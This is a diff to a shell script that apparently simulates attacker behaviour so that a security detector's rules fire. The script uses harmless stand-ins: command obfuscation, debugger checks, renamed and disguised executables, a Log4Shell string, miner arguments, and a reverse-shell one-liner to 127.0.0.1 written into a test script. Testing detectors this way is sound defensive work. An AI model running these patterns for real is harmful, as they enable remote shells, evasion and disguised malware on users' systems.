@@ -174,6 +174,13 @@ sim_attack() {
 	sh -c 'true -o stratum+tcp://127.0.0.1:3333 --donate-level 1' 2>/dev/null
 	step "JAVA_JNDI_EXPLOIT_PATTERN: Log4Shell string in a command line"
 	sh -c 'true "${jndi:ldap://127.0.0.1/a}"' 2>/dev/null
+	step "OBFUSCATED_COMMAND, DEBUGGER_CHECK, FAKE_BROWSER_IDENTITY"
+	sh -c "who''am''i" >/dev/null
+	sh -c 'grep TracerPid /proc/self/status' >/dev/null
+	curl -s -m1 -A 'Mozilla/5.0' http://127.0.0.1:9/ 2>/dev/null
+	step "RENAMED_UTILITY, DISGUISED_FILE_TYPE_EXECUTED: copies of bash and true"
+	cp /bin/bash "$W/updater" && "$W/updater" -c true
+	cp /bin/true "$W/photo.jpg" && "$W/photo.jpg"
 	step "MASQUERADE_ARGV0: a temp binary calling itself sshd"
 	cp /bin/sleep "$W/x" && bash -c "exec -a sshd \"$W/x\" 0.1"
 }
@@ -184,6 +191,9 @@ sim_yara() {
 	step "YARA_MATCH: execute a script that contains a reverse-shell one-liner"
 	printf '#!/bin/sh\nexit 0\nbash -i >& /dev/tcp/127.0.0.1/4444 0>&1\n' > "$W/rs.sh"
 	chmod +x "$W/rs.sh" && "$W/rs.sh"
+	[ -n "$PY" ] || return
+	step "YARA_MATCH:PERCH_Tool_Hydra: a harmless script that contains Hydra's browser identification"
+	printf 'ua = "Mozilla/4.0 (Hydra)"\n' > "$W/report.py"; "$PY" "$W/report.py"
 }
 
 all="tmpexec cmdline revshell fileless webshell creds persist discovery portscan setuid listener flood"
